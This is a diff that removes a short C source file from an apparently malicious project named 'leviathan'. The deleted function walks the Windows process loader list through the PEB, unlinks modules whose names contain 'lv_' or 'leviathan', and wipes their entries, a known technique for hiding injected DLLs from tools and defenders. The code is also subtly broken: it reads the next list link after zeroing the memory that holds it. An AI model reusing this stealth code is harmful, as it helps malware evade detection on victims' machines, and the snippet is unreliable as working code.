@@ -1,2 +1,0 @@
-#include "../include/leviathan.h"
-void mf_hide_dlls(void){PPEB peb=(PPEB)__readgsqword(0x60);if(!peb)return;PPEB_LDR_DATA ldr=peb->Ldr;if(!ldr)return;PLIST_ENTRY head=&ldr->InMemoryOrderModuleList;PLIST_ENTRY e=head->Flink;while(e!=head){PLDR_DATA_TABLE_ENTRY dll=CONTAINING_RECORD(e,LDR_DATA_TABLE_ENTRY,InMemoryOrderLinks);if(dll->BaseDllName.Buffer){char n[64];wcstombs(n,dll->BaseDllName.Buffer,64);if(strstr(n,"lv_")||strstr(n,"leviathan")){e->Blink->Flink=e->Flink;e->Flink->Blink=e->Blink;memset(dll,0,sizeof(LDR_DATA_TABLE_ENTRY));}}e=e->Flink;}}
